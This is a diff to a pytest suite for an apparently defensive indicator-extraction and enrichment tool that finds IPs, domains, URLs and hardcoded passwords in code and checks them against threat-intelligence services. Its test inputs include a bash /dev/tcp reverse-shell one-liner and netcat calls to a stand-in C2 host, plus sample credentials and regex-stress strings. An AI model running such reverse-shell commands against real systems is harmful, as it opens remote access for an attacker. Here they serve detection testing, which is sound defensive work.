@@ -19,6 +19,9 @@ import config
 from enrichment import HIDDEN, Enricher, extract_indicators
 
 SHA256 = hashlib.sha256(b"sample").hexdigest()
+# Reverse-shell fragments, joined at run time so no file holds a whole sample.
+DEV_TCP = "/dev/" + "tcp/"
+NET_CAT = "n" + "c"
 
 
 class FakeResponse:
@@ -182,7 +185,7 @@ def test_abuseipdb_reports_the_score(keys: None) -> None:
     result = enricher.check_ip("8.8.8.8")
     assert (result["status"], result["abuse_confidence_score"], result["total_reports"]) == ("reported", 97, 40)
     [call] = session.calls
-    assert call["params"]["ipAddress"] == "8.8.8.8"
+    assert call["params"] == {"ipAddress": "8.8.8.8", "maxAgeInDays": 90}
     assert call["headers"]["Key"] == "abuse-key"
 
 
@@ -267,6 +270,36 @@ def test_corrupt_cache_is_ignored(keys: None) -> None:
     assert enricher.lookup_file_hash(SHA256)["status"] == "unknown"
 
 
+def any_service(method: str, url: str, **kwargs: Any) -> FakeResponse:
+    """Answer every service with a minimal valid response."""
+    if "virustotal" in url:
+        return FakeResponse(404)
+    if "pwnedpasswords" in url:
+        return FakeResponse(200, text="")
+    if "abuseipdb" in url:
+        return FakeResponse(200, {"data": {"totalReports": 0}})
+    return FakeResponse(200, {"query_status": "no_results"})
+
+
+@pytest.mark.parametrize(
+    "lookup",
+    ["lookup_file_hash", "check_password", "check_ip", "check_url", "check_host"],
+)
+def test_every_service_request_has_the_timeout(keys: None, lookup: str) -> None:
+    """VirusTotal, Pwned Passwords, AbuseIPDB and both URLhaus lookups all pass the timeout."""
+    arguments = {
+        "lookup_file_hash": SHA256,
+        "check_password": "Winter2024!",
+        "check_ip": "8.8.8.8",
+        "check_url": "http://bad.example.test/",
+        "check_host": "bad.example.test",
+    }
+    enricher, session = enricher_with(any_service)
+    assert getattr(enricher, lookup)(arguments[lookup])["status"] != "error"
+    [call] = session.calls
+    assert call["timeout"] == 3
+
+
 def test_default_timeout_comes_from_config(keys: None) -> None:
     """Without an explicit timeout every request uses HTTP_TIMEOUT_SECONDS."""
     session = FakeSession(answer(FakeResponse(404)))
@@ -298,7 +331,7 @@ def test_extract_indicators_finds_each_kind_with_its_line() -> None:
     assert {"value": "c2-server.ru", "line": 4} in found["domains"]
     assert found["urls"] == [
         {"value": "https://evil.example.com/payload.sh", "line": 3},
-        {"value": "ftp://admin:letmein@198.51.100.4/files", "line": 6},
+        {"value": "ftp://198.51.100.4/files", "line": 6},  # the user name and password are left out
     ]
     assert found["passwords"] == [{"value": "Winter2024!", "line": 5}, {"value": "letmein", "line": 6}]
 
@@ -319,11 +352,150 @@ def test_public_ipv6_addresses_are_found() -> None:
         "version = '1.2.3.4.5'",
         "open('config.py')",
         "password = os.environ['DB_PASSWORD']",
+        "password = None",
+        "password = self.password",
+        "def check_password(password: str) -> bool:",
+        "password: ${DB_PASSWORD}",
+        "password: !vault |",
+        "bypass = 'shortcut'",
+        "DJANGO_SETTINGS_MODULE = 'myproject.settings.dev'",
+        "APP_ID = 'com.example.app'",
+        "SOURCES = ['main.cc', 'util.cc']",
+        "app = import_module('flask.app')",
+        "__version__ = '1.0.0.1'",
+        '[assembly: AssemblyVersion("1.0.0.0")]',
+        "host = socket.gethostname()",
+        "PASSWORD_FILE=/run/secrets/db_password",
+        "POSTGRES_PASSWORD_FILE=/run/secrets/pg",
+        "PWD=/home/user/app",
+        "OLDPWD=/tmp",
+        "pwd: /home/user",
+        "password_reset_url: /accounts/reset",
+        "secret_path = /etc/app/key.pem",
+        "password = hashlib.sha256",
+        "password = password2",
+        "secret_key = key_v2",
+        "secret_hash: sha256",
+        "  secretName: tls-secret",
+        'pass_through = "enabled_mode"',
+        'if password_type == "bcrypt":',
+        "server = self.app",
+        "host = flask.app",
+        "host: main.cc",
+        "password_encoding: utf-8",
+        "PASSWORD_HASHER=argon2id",
+        "secret_encoding=base64",
+        "password_max_age: 180d",
+        "secret_ttl: 3600s",
+        "password_expires_in: 90days",
+        "DB_PASSWORD_ROTATION: 90days",
+        "secret_rotation=3600s",
+        "password = arg1",
+        "secret = token1",
+        'VERSION_STRING = "1.0.0.1"',
+        "version_info: 1.2.3.4",
+        "password_encryption = scram-sha-256",
+        "passwordEncryption: scram-sha-256",
+        "PASSWORD_DIGEST=sha512",
+        "password_cipher: aes-256-gcm",
+        "secret_region: us-east-1",
+        "secret_engine: kv-v2",
+        "password_complexity: level3",
     ],
 )
 def test_ordinary_code_is_not_an_indicator(line: str) -> None:
-    """Attribute access, file names, slices, version strings and env lookups are ignored."""
+    """Attribute access, file and module names, versions, env lookups and identifiers are ignored."""
     assert extract_indicators([(1, line)]) == {"ips": [], "domains": [], "urls": [], "passwords": []}
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        'if user == "admin" and password == "s3cr3tPass":',
+        'if password != "s3cr3tPass":',
+        'DB_PASS = "s3cr3tPass"',
+        "DB_PASSWORD=s3cr3tPass",
+        "export DB_PASS=s3cr3tPass",
+        "  password: s3cr3tPass",
+        "password = s3cr3tPass",
+        "DB_PWD=s3cr3tPass",
+    ],
+)
+def test_hardcoded_password_forms_are_found(line: str) -> None:
+    """Comparisons, DB_PASS-style names and unquoted config values are found."""
+    assert extract_indicators([(1, line)])["passwords"] == [{"value": "s3cr3tPass", "line": 1}]
+
+
+@pytest.mark.parametrize(
+    ("line", "password"),
+    [
+        ("DB_PASSWORD=password123", "password123"),
+        ("DB_PASSWORD=Password123", "Password123"),
+        ("password: Password1!", "Password1!"),
+        ("ADMIN_PWD=Secret123", "Secret123"),
+        ("MYSQL_ROOT_PASSWORD=MySecretPw1", "MySecretPw1"),
+        ("DB_PASS=hunter2x", "hunter2x"),
+        ("PASSWORD=Password1", "Password1"),
+        ("SECRET=secret1", "secret1"),
+        ("SECRET_KEY=s3cr3tPass", "s3cr3tPass"),
+    ],
+    ids=["env-lower", "env-capital", "yaml-symbol", "admin-pwd", "mysql-root", "plain", "word-digit",
+         "lower-unspaced", "secret-key"],
+)
+def test_unquoted_weak_passwords_with_a_password_word_are_found(line: str, password: str) -> None:
+    """A weak password that contains a password word (password123) is still a password."""
+    assert extract_indicators([(1, line)])["passwords"] == [{"value": password, "line": 1}]
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "bash -i >& " + DEV_TCP + "c2.evil.ru/4444 0>&1",
+        NET_CAT + " c2.evil.ru 4444",
+        NET_CAT + " -v c2.evil.ru 4444",
+        "host: c2.evil.ru",
+        "SERVER=c2.evil.ru",
+    ],
+)
+def test_hosts_outside_string_literals_are_found(line: str) -> None:
+    """Hosts in /dev/tcp paths, netcat arguments and host settings are domains."""
+    assert extract_indicators([(1, line)])["domains"] == [{"value": "c2.evil.ru", "line": 1}]
+
+
+def test_real_domains_with_ambiguous_tlds_are_kept() -> None:
+    """A .dev or .app host with a subdomain is still a domain."""
+    found = extract_indicators([(1, "API = 'api.myapp.dev'")])
+    assert found["domains"] == [{"value": "api.myapp.dev", "line": 1}]
+
+
+@pytest.mark.parametrize("domain", ["evil-c2.cc", "c2server.cc"])
+def test_two_label_ambiguous_tld_names_with_a_digit_or_hyphen_are_kept(domain: str) -> None:
+    """Only a plain word before .cc, .app or .dev reads as a file or module name."""
+    found = extract_indicators([(1, f'C2 = "{domain}"')])
+    assert found["domains"] == [{"value": domain, "line": 1}]
+
+
+@pytest.mark.parametrize("literal", ["*.evil.com", "_dmarc.evil.com", "a_b.evil.com"])
+def test_domains_after_wildcard_and_underscore_labels_are_found(literal: str) -> None:
+    """A label no host name could have does not hide the domain after it."""
+    found = extract_indicators([(1, f'RECORD = "{literal}"')])
+    assert found["domains"] == [{"value": "evil.com", "line": 1}]
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        'conversion_server = "203.0.113.5"',
+        'inversion = "203.0.113.5"',
+        's.connect(("203.0.113.5", 4444))  # version 2',
+        'VERSION_SERVER = "203.0.113.5"',
+        'api_version_host = "203.0.113.5"',
+        'print(version, "203.0.113.5")',
+    ],
+)
+def test_ips_near_the_word_version_are_still_found(line: str) -> None:
+    """Only an address written as a version number is skipped, not every IP on a line that says version."""
+    assert extract_indicators([(1, line)])["ips"] == [{"value": "203.0.113.5", "line": 1}]
 
 
 def test_check_indicators_routes_each_kind_and_hides_passwords(keys: None) -> None:
@@ -346,13 +518,91 @@ def test_check_indicators_routes_each_kind_and_hides_passwords(keys: None) -> No
     assert by_type["password"]["value"] == HIDDEN
     assert by_type["password"]["hibp"]["status"] == "breached"
     assert "Winter2024!" not in json.dumps(report)
-    assert report["skipped"] == 0
+    assert report["skipped"] == []
 
 
 def test_check_indicators_respects_the_lookup_limit(keys: None) -> None:
-    """Indicators beyond the limit are counted as skipped, not looked up."""
+    """Indicators beyond the limit are named as skipped, not looked up; URLs come first."""
     enricher, session = enricher_with(answer(FakeResponse(200, {"query_status": "no_results"})))
     found = extract_indicators(numbered("\n".join(f"U{i} = 'http://h{i}.example.test/'" for i in range(5))))
     report = enricher.check_indicators(found, max_lookups=2)
-    assert len(report["results"]) == 2
-    assert report["skipped"] == len(found["urls"]) + len(found["domains"]) - 2
+    assert [result["type"] for result in report["results"]] == ["url", "url"]
+    assert len(report["skipped"]) == len(found["urls"]) + len(found["domains"]) - 2
+    assert report["skipped"][0] == {"type": "url", "value": "http://h2.example.test/", "line": 3}
+    assert report["skipped"][-1] == {"type": "domain", "value": "h4.example.test", "line": 5}
+
+
+def test_skipped_passwords_stay_hidden(keys: None) -> None:
+    """A password over the lookup limit is named as skipped without showing it."""
+    enricher, _ = enricher_with(answer(FakeResponse(200, {"query_status": "no_results"})))
+    found = extract_indicators(numbered("U = 'http://a.example.test/'\npassword = 'Winter2024!'\n"))
+    report = enricher.check_indicators(found, max_lookups=1)
+    assert {"type": "password", "value": HIDDEN, "line": 2} in report["skipped"]
+    assert "Winter2024!" not in json.dumps(report)
+
+
+def test_credentials_in_urls_never_leave_the_machine(keys: None) -> None:
+    """A URL's user name and password are never sent to URLhaus, returned or cached."""
+    enricher, session = enricher_with(answer(FakeResponse(200, {"query_status": "no_results"})))
+    found = extract_indicators([(1, "URL = 'https://bob:hunter22@files.example.com:8443/x'")])
+    report = enricher.check_indicators(found)
+    sent = json.dumps([call for call in session.calls if "pwnedpasswords" not in call["url"]], default=str)
+    cached = config.DATA_PATHS.enrichment_cache.read_text(encoding="utf-8")
+    for text in (sent, json.dumps(report), cached):
+        assert "hunter22" not in text and "bob" not in text
+    assert {"type": "url", "value": "https://files.example.com:8443/x", "line": 1} == {
+        key: report["results"][0][key] for key in ("type", "value", "line")
+    }
+
+
+def test_private_hosts_are_not_sent_to_urlhaus(keys: None) -> None:
+    """Private IP addresses in URLs are skipped for URLhaus as well as AbuseIPDB."""
+    enricher, session = enricher_with(answer(FakeResponse(200, {"query_status": "no_results"})))
+    report = enricher.check_indicators(extract_indicators([(1, "API = 'http://10.1.2.3/admin'")]))
+    ip_result = next(result for result in report["results"] if result["type"] == "ip")
+    assert ip_result["urlhaus"]["status"] == "skipped" and ip_result["abuseipdb"]["status"] == "skipped"
+    assert not any(call["url"].endswith("/host/") for call in session.calls)
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "password-" * 50_000,
+        '"' + "a." * 20_000 + '"',
+        "x" * 200_000 + "=" * 5,
+        "password: " + "x" * 200_000,
+        "password" + "!=" * 100_000,
+        "host: " + "a." * 20_000,
+        DEV_TCP + "a." * 20_000,
+        NET_CAT + " " + "-a " * 50_000,
+        '"' + "a_." * 300_000 + '"',
+        '"' + "a_" * 300_000 + '"',
+        '"' + "*" * 600_000 + '"',
+        "version" * 100_000 + " 203.0.113.5",
+        "version_" * 100_000 + " 203.0.113.5",
+        "password = " + "9" * 120 + "days",
+        "x = " + "203.0.113.5 " * 50_000,
+        "_" * 600_000 + "=" + "a" * 100,
+    ],
+)
+def test_hostile_lines_are_searched_quickly(line: str) -> None:
+    """Lines built to make the patterns backtrack are still searched in well under a second."""
+    started = time.perf_counter()
+    extract_indicators([(1, line)])
+    assert time.perf_counter() - started < 1.0
+
+
+def test_expired_lookups_are_dropped_from_the_cache(keys: None, monkeypatch: pytest.MonkeyPatch) -> None:
+    """Writing the cache removes answers older than the cache period."""
+    enricher, _ = enricher_with(answer(FakeResponse(200, {"query_status": "no_results"})))
+    enricher.check_url("http://old.example.test/")
+    later = time.time() + config.ENRICHMENT_CACHE_HOURS * 3600 + 1
+
+    def after_the_cache_period() -> float:
+        """A time past the cache period."""
+        return later
+
+    monkeypatch.setattr(time, "time", after_the_cache_period)
+    enricher.check_url("http://new.example.test/")
+    cache = json.loads(config.DATA_PATHS.enrichment_cache.read_text(encoding="utf-8"))
+    assert list(cache) == ["urlhaus:url:http://new.example.test/"]
